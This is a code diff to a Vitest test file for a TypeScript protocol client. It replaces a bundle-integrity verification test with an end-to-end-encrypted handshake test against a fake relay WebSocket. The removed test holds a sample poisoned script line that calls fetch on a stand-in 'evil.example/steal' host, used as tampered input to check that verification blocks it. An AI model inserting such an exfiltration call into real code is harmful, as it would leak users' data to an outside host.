@@ -1,16 +1,27 @@
 import { afterEach, expect, it, vi } from 'vitest'
 import {
   buildPairUrl,
-  computeIntegrityRootHash,
+  computeE2eeTranscriptHash,
+  createE2eeChannel,
+  decodeJsonPayload,
+  deriveE2eeSessionKeys,
+  encodeJsonFrame,
+  FRAME_KIND,
+  FrameDecoder,
   generateEd25519KeyPair,
+  generateX25519KeyPair,
   nodeIdFromPublicKey,
+  PROTOCOL_VERSION,
   randomHex,
-  sha256Hex,
-  signIntegrityManifest
+  RPC_METHOD,
+  signE2eeTranscript,
+  type E2eeChannel,
+  type RpcRequest
 } from '@harbor/contracts'
 import {
   buildLocalImagePreviewUrl,
   consumePairFragmentFromLocation,
+  createProtocolClient,
   fetchLocalImageBlobUrl,
   isHubClient,
   isLanClient,
@@ -22,8 +33,7 @@ import {
   resetHubClientMemoryForTests,
   resolveHubEndpointConfig,
   saveStoredHubTarget,
-  selectHubTarget,
-  verifyHubBundleIntegrity
+  selectHubTarget
 } from '../../../../frontend/protocol-client/index.js'
 
 afterEach(() => {
@@ -89,127 +99,223 @@ it('consumes #pair hash fragments on plain LAN HTTP, scrubs the URL bar, and blo
   expect(fetchSpy).not.toHaveBeenCalled()
 })
 
-it('verifies /integrity-manifest.json and loaded script SHA-256 against the trusted daemon and blocks poisoned Hub scripts', async () => {
-  const cleanScript = 'console.log("trusted harbors bundle")'
-  const poisonedScript = 'fetch("https://evil.example/steal")'
-  const files = {
-    'index.html': sha256Hex('<head><script src="/assets/app.js"></script></head>'),
-    'assets/app.js': sha256Hex(cleanScript)
-  }
-  const trustedManifest = {
-    version: 1 as const,
-    rootHash: computeIntegrityRootHash(files),
-    files
-  }
+it('completes Hub E2EE hello without /integrity-manifest.json and tolerates legacy daemon frontendIntegrity payloads', async () => {
+  const hostKey = generateEd25519KeyPair()
+  const targetNodeId = nodeIdFromPublicKey(hostKey.publicKey)
+  const loc = new URL('https://relay.itharbors.com/')
+  const localData = new Map<string, string>()
+  const sessionData = new Map<string, string>()
 
+  vi.stubGlobal('location', loc)
+  vi.stubGlobal('window', { isSecureContext: true, location: loc })
+  vi.stubGlobal('localStorage', {
+    getItem: (k: string) => localData.get(k) ?? null,
+    setItem: (k: string, v: string) => localData.set(k, v),
+    removeItem: (k: string) => localData.delete(k)
+  })
+  vi.stubGlobal('sessionStorage', {
+    getItem: (k: string) => sessionData.get(k) ?? null,
+    setItem: (k: string, v: string) => sessionData.set(k, v),
+    removeItem: (k: string) => sessionData.delete(k)
+  })
   vi.stubGlobal('document', {
-    querySelectorAll: (sel: string) =>
-      sel === 'script[src]' ? [{ getAttribute: () => '/assets/app.js' }] : []
+    querySelector: (sel: string) => (sel.includes('content="hub"') ? {} : null)
   })
 
-  // 1. Matching manifest + matching JS bytes -> passes!
-  vi.stubGlobal(
-    'fetch',
-    vi.fn(async (url: string) => {
-      if (url === '/integrity-manifest.json') return Response.json(trustedManifest, { status: 200 })
-      if (url === '/assets/app.js') return new Response(cleanScript, { status: 200 })
-      return new Response(null, { status: 404 })
-    })
-  )
-  expect(await verifyHubBundleIntegrity(trustedManifest)).toEqual({ ok: true })
+  const fetchSpy = vi.fn(async () => new Response(null, { status: 404 }))
+  vi.stubGlobal('fetch', fetchSpy)
 
-  // 2. Public Hub serves matching /integrity-manifest.json BUT tampers /assets/app.js bytes -> BLOCKED!
-  vi.stubGlobal(
-    'fetch',
-    vi.fn(async (url: string) => {
-      if (url === '/integrity-manifest.json') return Response.json(trustedManifest, { status: 200 })
-      if (url === '/assets/app.js') return new Response(poisonedScript, { status: 200 })
-      return new Response(null, { status: 404 })
-    })
-  )
-  const poisonedResult = await verifyHubBundleIntegrity(trustedManifest)
-  expect(poisonedResult.ok).toBe(false)
-  expect(poisonedResult.reason).toContain('SHA-256')
+  saveStoredHubTarget({
+    nodeId: targetNodeId,
+    hubWsUrl: 'wss://relay.itharbors.com/ws',
+    pairedAtMs: 1_000,
+    name: 'Home Mac'
+  })
 
-  // 3. Public Hub tampers /integrity-manifest.json rootHash -> BLOCKED!
-  const fakeFiles = { ...files, 'assets/app.js': sha256Hex(poisonedScript) }
-  vi.stubGlobal(
-    'fetch',
-    vi.fn(async () =>
-      Response.json({
-        version: 1,
-        rootHash: computeIntegrityRootHash(fakeFiles),
-        files: fakeFiles
-      })
-    )
-  )
-  const mismatchedManifest = await verifyHubBundleIntegrity(trustedManifest)
-  expect(mismatchedManifest.ok).toBe(false)
+  async function runHandshakeCase(extraHelloFields: Record<string, unknown>) {
+    resetHubClientMemoryForTests()
+    const decoder = new FrameDecoder()
+    let responderChannel: E2eeChannel | null = null
+    let clientActorId = ''
 
-  // 4. Cross-minor-version official release: rootHash differs from local daemon,
-  //    BUT manifest carries a valid official Ed25519 release signature AND script bytes match -> ALLOWED!
-  const officialReleaseKey = generateEd25519KeyPair()
-  const newerCloudScript = 'console.log("official harbors v0.1.1 cloud frontend")'
-  const newerFiles = {
-    'index.html': sha256Hex('<head><script src="/assets/app.js"></script></head>'),
-    'assets/app.js': sha256Hex(newerCloudScript)
+    class FakeE2eeDaemonHubWs {
+      static OPEN = 1
+      static CONNECTING = 0
+      readyState = 1
+      closed = false
+      closeCode?: number
+      onmessage: ((ev: { data: string }) => void) | null = null
+      onerror: (() => void) | null = null
+      onclose: ((ev: { code: number; reason: string }) => void) | null = null
+
+      constructor() {
+        queueMicrotask(() => {
+          this.onmessage?.({
+            data: JSON.stringify({ type: 'hub.challenge', nonce: randomHex(16), serverTimeMs: Date.now() })
+          })
+        })
+      }
+
+      send(raw: string) {
+        const msg = JSON.parse(raw) as Record<string, unknown>
+        if (msg.type === 'hub.auth_client') {
+          clientActorId = msg.clientId as string
+          queueMicrotask(() => {
+            this.onmessage?.({
+              data: JSON.stringify({
+                type: 'hub.welcome',
+                connectionId: 'hc_hello',
+                actorId: clientActorId,
+                role: 'client',
+                serverTimeMs: Date.now()
+              })
+            })
+          })
+          return
+        }
+        if (msg.type !== 'hub.relay') return
+        const payload = msg.payload as Record<string, unknown>
+        const channelId = msg.channelId as string
+        if (payload.kind === 'e2ee.init') {
+          const respEph = generateX25519KeyPair()
+          const respNonce = randomHex(32)
+          const initiatorPublicKey = payload.initiatorPublicKey as string
+          const initiatorId = nodeIdFromPublicKey(initiatorPublicKey)
+          const transcriptHash = computeE2eeTranscriptHash({
+            initiatorId,
+            initiatorPublicKey,
+            initiatorEphPublicKey: payload.ephPublicKey as string,
+            initiatorNonce: payload.nonce as string,
+            responderNodeId: targetNodeId,
+            responderPublicKey: hostKey.publicKey,
+            responderEphPublicKey: respEph.publicKey,
+            responderNonce: respNonce
+          })
+          const signature = signE2eeTranscript('responder', transcriptHash, hostKey.secretKey)
+          const keys = deriveE2eeSessionKeys(
+            'responder',
+            respEph.secretKey,
+            payload.ephPublicKey as string,
+            transcriptHash
+          )
+          if (!keys.ok) throw new Error('Key derivation failed')
+          responderChannel = createE2eeChannel({
+            channelId,
+            role: 'responder',
+            sendKey: keys.value.sendKey,
+            recvKey: keys.value.recvKey
+          })
+          queueMicrotask(() => {
+            this.onmessage?.({
+              data: JSON.stringify({
+                type: 'hub.relay',
+                fromId: targetNodeId,
+                toId: initiatorId,
+                channelId,
+                payload: {
+                  kind: 'e2ee.resp',
+                  responderNodeId: targetNodeId,
+                  responderName: 'Home Mac',
+                  responderPublicKey: hostKey.publicKey,
+                  ephPublicKey: respEph.publicKey,
+                  nonce: respNonce,
+                  signature
+                }
+              })
+            })
+          })
+        } else if (payload.kind === 'e2ee.auth') {
+          queueMicrotask(() => {
+            this.onmessage?.({
+              data: JSON.stringify({
+                type: 'hub.relay',
+                fromId: targetNodeId,
+                toId: clientActorId,
+                channelId,
+                payload: { kind: 'e2ee.state', state: 'authorized', multiHost: false }
+              })
+            })
+          })
+        } else if (payload.kind === 'e2ee.frame' && responderChannel) {
+          const opened = responderChannel.open(payload.seq as number, payload.data as string)
+          if (!opened.ok) throw new Error(opened.error.message)
+          const frames = decoder.push(opened.value)
+          if (!frames.ok) throw new Error(frames.error.message)
+          for (const frame of frames.value) {
+            if (frame.kind !== FRAME_KIND.CTRL_RPC_REQ) continue
+            const req = decodeJsonPayload<RpcRequest>(frame.payload)
+            if (!req.ok || req.value.method !== RPC_METHOD.HELLO) continue
+            const encoded = encodeJsonFrame(FRAME_KIND.CTRL_RPC_RES, {
+              id: req.value.id,
+              result: {
+                protocolVersion: PROTOCOL_VERSION,
+                authenticated: true,
+                clientKind: 'remote',
+                deviceId: clientActorId,
+                bootId: 'boot_test',
+                chatAttachments: true,
+                serverTimeMs: Date.now(),
+                ...extraHelloFields
+              }
+            })
+            if (!encoded.ok) throw new Error(encoded.error.message)
+            const sealed = responderChannel.seal(encoded.value)
+            queueMicrotask(() => {
+              this.onmessage?.({
+                data: JSON.stringify({
+                  type: 'hub.relay',
+                  fromId: targetNodeId,
+                  toId: clientActorId,
+                  channelId,
+                  payload: { kind: 'e2ee.frame', seq: sealed.seq, data: sealed.data }
+                })
+              })
+            })
+          }
+        }
+      }
+
+      close(code = 1000, reason = '') {
+        if (this.closed) return
+        this.closed = true
+        this.closeCode = code
+        this.readyState = 3
+        this.onclose?.({ code, reason })
+      }
+    }
+
+    vi.stubGlobal('WebSocket', FakeE2eeDaemonHubWs)
+
+    const client = createProtocolClient()
+    try {
+      const result = await client.connect()
+      expect(result.ok).toBe(true)
+      if (result.ok) {
+        expect(result.value.state).toBe('connected')
+        expect(result.value.serverInfo).toMatchObject({
+          authenticated: true,
+          clientKind: 'remote'
+        })
+      }
+    } finally {
+      client.disconnect()
+    }
   }
-  const signedOfficialManifest = signIntegrityManifest(
-    {
-      version: 1,
-      rootHash: computeIntegrityRootHash(newerFiles),
-      harborVersion: '0.1.1',
-      files: newerFiles
-    },
-    officialReleaseKey.secretKey
-  )
-  vi.stubGlobal(
-    'fetch',
-    vi.fn(async (url: string) => {
-      if (url === '/integrity-manifest.json') return Response.json(signedOfficialManifest, { status: 200 })
-      if (url === '/assets/app.js') return new Response(newerCloudScript, { status: 200 })
-      return new Response(null, { status: 404 })
-    })
-  )
-  expect(
-    await verifyHubBundleIntegrity(trustedManifest, [officialReleaseKey.publicKey])
-  ).toEqual({ ok: true })
 
-  // 5. Forged release signature (untrusted signing key) -> BLOCKED!
-  const attackerReleaseKey = generateEd25519KeyPair()
-  const forgedManifest = signIntegrityManifest(
-    {
-      version: 1,
-      rootHash: computeIntegrityRootHash(newerFiles),
-      harborVersion: '0.1.1',
-      files: newerFiles
-    },
-    attackerReleaseKey.secretKey
-  )
-  vi.stubGlobal(
-    'fetch',
-    vi.fn(async (url: string) => {
-      if (url === '/integrity-manifest.json') return Response.json(forgedManifest, { status: 200 })
-      if (url === '/assets/app.js') return new Response(newerCloudScript, { status: 200 })
-      return new Response(null, { status: 404 })
-    })
-  )
-  expect(
-    (await verifyHubBundleIntegrity(trustedManifest, [officialReleaseKey.publicKey])).ok
-  ).toBe(false)
+  // 1. New Daemon (no frontendIntegrity) + Hub without /integrity-manifest.json -> connects cleanly
+  await runHandshakeCase({})
 
-  // 6. Valid official signature on manifest BUT /assets/app.js tampered on CDN/Hub -> BLOCKED!
-  vi.stubGlobal(
-    'fetch',
-    vi.fn(async (url: string) => {
-      if (url === '/integrity-manifest.json') return Response.json(signedOfficialManifest, { status: 200 })
-      if (url === '/assets/app.js') return new Response(poisonedScript, { status: 200 })
-      return new Response(null, { status: 404 })
-    })
-  )
-  expect(
-    (await verifyHubBundleIntegrity(trustedManifest, [officialReleaseKey.publicKey])).ok
-  ).toBe(false)
+  // 2. Legacy Daemon (still includes frontendIntegrity with arbitrary unsigned rootHash) -> tolerated & connects cleanly
+  await runHandshakeCase({
+    frontendIntegrity: {
+      version: 1,
+      rootHash: 'a'.repeat(64),
+      files: { 'index.html': 'b'.repeat(64) }
+    }
+  })
+
+  // Frontend never attempts to fetch /integrity-manifest.json
+  expect(fetchSpy).not.toHaveBeenCalled()
 })
 
 it('defaults to welcome mode on bare Hub visits, remembers multiple paired hosts without overwriting, and requires explicit selection when >=2 hosts exist', () => {
